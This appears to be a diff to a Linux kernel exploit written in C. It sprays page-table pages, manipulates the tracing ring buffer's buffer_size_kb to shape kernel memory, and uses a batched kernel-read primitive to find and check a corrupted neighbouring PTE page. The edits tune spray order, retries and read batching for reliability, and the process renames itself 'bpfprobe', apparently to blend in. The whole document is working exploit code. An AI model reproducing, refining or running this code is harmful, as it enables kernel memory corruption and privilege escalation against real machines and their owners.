@@ -405,6 +405,7 @@ static uint8_t *spray_pte_pages(int regions, const char *tag) {
     return (uint8_t *)base;
 }
 
+#define KB_PRE_HOOK() ccs_hist_remove()
 #include "kread_batch.inc"
 
 /* ---------------- cleanup ---------------- */
@@ -484,6 +485,12 @@ static int precheck(void) {
     if (g_orig_buf_kb <= 0) { logmsg("PRECHECK bad buffer_size_kb=%d", g_orig_buf_kb); ok = 0; }
     if (!ok) return -1;
     logmsg("PRECHECK ok buffer=%d (orig pages ~%d)", g_orig_buf_kb, (int)((long)g_orig_buf_kb * 1024 / 4080));
+    if ((long)g_orig_buf_kb * 1024 / 4080 < 4000) {
+        /* grow the ring to 16387 KB (~4113 pages) for the spray arithmetic;
+         * cleanup restores the original value */
+        write_plain(TR "/buffer_size_kb", "16387");
+        logmsg("PRECHECK raised buffer_size_kb %d -> 16387 (restored at cleanup)", g_orig_buf_kb);
+    }
     return 0;
 }
 
@@ -806,6 +813,7 @@ static int round32(int target, uint64_t input_buf, const uint64_t *q, int nq, co
     return -1;
 }
 
+
 int main(int argc, char **argv) {
     int spray_n = 3968;
     int spray_b = 8;
@@ -814,8 +822,9 @@ int main(int argc, char **argv) {
     if (argc > 3) g_rcpu = atoi(argv[3]);
     if (argc > 4) g_pa_base = strtoull(argv[4], NULL, 0);
     if (argc > 5) spray_b = atoi(argv[5]);
-    int grow_kb = 11;
+    int grow_kb = 504;
     if (argc > 6) grow_kb = atoi(argv[6]);
+    { const char *tc = getenv("TCPU"); if (tc) g_tcpu = atoi(tc); }
     g_pid = (int)syscall(SYS_gettid);
     prctl(PR_SET_NAME, "bpfprobe", 0, 0, 0);
     logmsg("A5 start tid=%d uid=%d slide=0x%llx pa_base=0x%llx spray=%d spray_b=%d target_cpu=%d read_cpu=%d",
@@ -887,15 +896,6 @@ int main(int argc, char **argv) {
         logmsg("shrink: buffer_size_kb=%s", cur);
         check(atoi(cur) == 7, "shrink_to_2_pages"); tmark("shrink");
     }
-    for (int c = 0; c < 8; c++) {
-        pin_cpu(c);
-        uint8_t *sb = spray_pte_pages(spray_n, "A");
-        if (sb == NULL) { logmsg("ABORT spray cpu%d", c); cleanup(); return 5; }
-        g_spray[c] = sb;
-        g_spray_regions[c] = spray_n;
-        gmap_add(sb, spray_n);
-    }
-    tmark("sprayA_done");
     pin_cpu(g_tcpu);
     {
         char gkb[16]; snprintf(gkb, sizeof(gkb), "%d", grow_kb);
@@ -911,6 +911,16 @@ int main(int argc, char **argv) {
         uint8_t *sb = spray_pte_pages(spray_b, "B");
         if (sb) { g_spray_b = sb; g_spray_b_n = spray_b; gmap_add(sb, spray_b); }
     }
+    tmark("sprayB_done");
+    for (int c = 0; c < 8; c++) {
+        pin_cpu(c);
+        uint8_t *sb = spray_pte_pages(spray_n, "A");
+        if (sb == NULL) { logmsg("ABORT spray cpu%d", c); cleanup(); return 5; }
+        g_spray[c] = sb;
+        g_spray_regions[c] = spray_n;
+        gmap_add(sb, spray_n);
+    }
+    tmark("sprayA_done");
 
     /* Phase 3: verify neighbour via 99163 (batched cc_b reads where profitable) */
     pin_cpu(g_rcpu);
@@ -945,24 +955,17 @@ int main(int argc, char **argv) {
     uint64_t pte_zero = (g_pa_base + OFF_PA_Z) | PTE_ZERO_FLAGS;
     logmsg("pte_zero=0x%llx", (unsigned long long)pte_zero);
     uint64_t nr_pages = 0;
-    enum { MAXP = 16 };
+    enum { MAXP = 128 };
     int np = 0;
     uint64_t bp[MAXP], pg[MAXP];
     int good[MAXP];
     int target = -1;
-    for (int attempt = 0; attempt < 6 && target < 0; attempt++) {
+    for (int attempt = 0; attempt < 8 && target < 0; attempt++) {
         if (attempt > 0) {
-            /* retry replicating attempt 0: grow ring back to orig, shrink to 2 pages,
-             * full 8-CPU spray, grow to grow_kb, spray_b */
+            /* retry: shrink back to 2 pages and grow again; the attempt-0 PTE
+             * spray stays mapped, only spray_b is repeated on g_tcpu */
             pin_cpu(g_tcpu);
-            char okb[16]; snprintf(okb, sizeof(okb), "%d", g_orig_buf_kb);
-            write_plain(TR "/buffer_size_kb", okb);
             write_plain(TR "/buffer_size_kb", "7");
-            for (int c = 0; c < 8; c++) {
-                pin_cpu(c);
-                uint8_t *sb2 = spray_pte_pages(spray_n, "R");
-                if (sb2) gmap_add(sb2, spray_n);
-            }
             pin_cpu(g_tcpu);
             char gkb[16]; snprintf(gkb, sizeof(gkb), "%d", grow_kb);
             write_plain(TR "/buffer_size_kb", gkb);
@@ -971,7 +974,7 @@ int main(int argc, char **argv) {
                 if (sb3) { g_spray_b = sb3; g_spray_b_n = spray_b; gmap_add(sb3, spray_b); }
             }
             pin_cpu(g_rcpu);
-            logmsg("phase3 retry attempt=%d (full respray, maps=%d)", attempt, g_maps_cnt);
+            logmsg("phase3 retry attempt=%d (shrink+grow+spray_b)", attempt);
         }
         nr_pages = (uint64_t)((grow_kb * 1024 + 4079) / 4080);
         logmsg("nr_pages~%llu (grow_kb=%d attempt=%d)", (unsigned long long)nr_pages, grow_kb, attempt);
@@ -985,18 +988,22 @@ int main(int argc, char **argv) {
         }
         tmark("p3_bpwalk");
         {
-            uint64_t ra[MAXP]; uint64_t rv[MAXP];
-            for (int i = 0; i < np; i++) { ra[i] = bp[i] + 0x38; rv[i] = 0; }
-            kb_read_u64s(ra, rv, np);
-            for (int i = 0; i < np; i++) pg[i] = rv[i];
+            for (int b0 = 0; b0 < np; b0 += 32) {
+                int cnt = np - b0 > 32 ? 32 : np - b0;
+                uint64_t ra[32]; uint64_t rv[32];
+                for (int i = 0; i < cnt; i++) { ra[i] = bp[b0 + i] + 0x38; rv[i] = 0; }
+                kb_read_u64s(ra, rv, cnt);
+                for (int i = 0; i < cnt; i++) pg[b0 + i] = rv[i];
+            }
         }
         tmark("p3_pg");
         memset(good, 0, sizeof(good));
         {
-            uint32_t lo_exp = (uint32_t)(pte_zero & 0xffffffffULL);
             uint8_t hi_exp = (uint8_t)((pte_zero >> 56) & 0xff);
-            for (int b0 = 0; b0 < np; b0 += 4) {
-                int cnt = np - b0 > 4 ? 4 : np - b0;
+            /* 2 slots per page: low 4 bytes of PTE[0] (pte_zero) + top byte at +7 */
+            uint32_t lo6 = (uint32_t)(pte_zero & 0xffffffffULL);
+            for (int b0 = 0; b0 < np; b0 += 8) {
+                int cnt = np - b0 > 8 ? 8 : np - b0;
                 uint64_t ra[16]; uint8_t out[16][16]; int olen[16]; int nreq = 0; int ci[16];
                 for (int k = 0; k < cnt; k++) {
                     int i = b0 + k;
@@ -1004,22 +1011,20 @@ int main(int argc, char **argv) {
                     uint64_t nb = pg[i] + 4096;
                     ci[nreq] = i; ra[nreq++] = nb;
                     ci[nreq] = i; ra[nreq++] = nb + 7;
-                    ci[nreq] = i; ra[nreq++] = nb + 8;
-                    ci[nreq] = i; ra[nreq++] = nb + 15;
                 }
                 if (nreq == 0) continue;
-                int rc = kb_read_raw(ra, nreq, out, olen);
+                int rc = kb_read_raw_adapt(ra, nreq, out, olen);
                 if (rc != 0) { logmsg("sig batch failed rc=%d", rc); continue; }
-                for (int k = 0; k + 3 < nreq; k += 4) {
+                for (int k = 0; k + 1 < nreq; k += 2) {
                     int i = ci[k];
-                    int q0ok = (olen[k] == 4 && memcmp(out[k], &lo_exp, 4) == 0 && olen[k+1] >= 1 && out[k+1][0] == hi_exp);
-                    int q1ok = (olen[k+2] == 4 && memcmp(out[k+2], &lo_exp, 4) == 0 && olen[k+3] >= 1 && out[k+3][0] == hi_exp);
-                    good[i] = (q0ok && q1ok);
+                    int q0ok = (olen[k] == 4 && memcmp(out[k], &lo6, 4) == 0 &&
+                                olen[k+1] >= 1 && out[k+1][0] == hi_exp);
+                    good[i] = q0ok;
                 }
             }
         }
         tmark("p3_sig");
-        for (int i = 0; i < np; i++) if (good[i]) logmsg("good[%d] pg=0x%llx", i, (unsigned long long)pg[i]);
+        for (int i = 0; i < np; i++) logmsg("ring[%d] pg=0x%llx good=%d", i, (unsigned long long)pg[i], good[i]);
         for (int i = np - 1; i >= 0; i--) if (good[i]) { target = i; break; }
         logmsg("VERIFY attempt=%d target_idx=%d (np=%d)", attempt, target, np);
     }
@@ -1159,7 +1164,7 @@ int main(int argc, char **argv) {
     /* Phase 10: 99163 readback of neighbour PTE page (batched, 2 slots/entry) */
     logmsg("phase10: 99163 readback");
     pin_cpu(g_rcpu);
-    static const int chk[9] = { 0, 1, 16, 17, 18, 44, 256, 300, 511 };
+    static const int chk[9] = { 0, 1, 16, 17, 18, 44, 256, 300, 510 };
     int rb_ok = 1;
     {
         uint32_t lo_exp = (uint32_t)(pte_zero & 0xffffffffULL);
@@ -1172,7 +1177,13 @@ int main(int argc, char **argv) {
                 uint64_t a = pg[target] + 4096 + (uint64_t)chk[i] * 8;
                 ra[nreq++] = a; ra[nreq++] = a + 7;
             }
-            int rc = kb_read_raw(ra, nreq, out, olen);
+            int rc = -1; int okall = 0;
+            for (int tr = 0; tr < 3 && !okall; tr++) {
+                rc = kb_read_raw_adapt(ra, nreq, out, olen);
+                okall = (rc == 0);
+                if (okall) for (int k = 0; k < cnt; k++)
+                    if (olen[2*k] < 0 || olen[2*k+1] < 0) okall = 0;
+            }
             for (int k = 0; k < cnt; k++) {
                 int i = i0 + k;
                 int ok = (rc == 0 && olen[2*k] == 4 && memcmp(out[2*k], &lo_exp, 4) == 0 &&
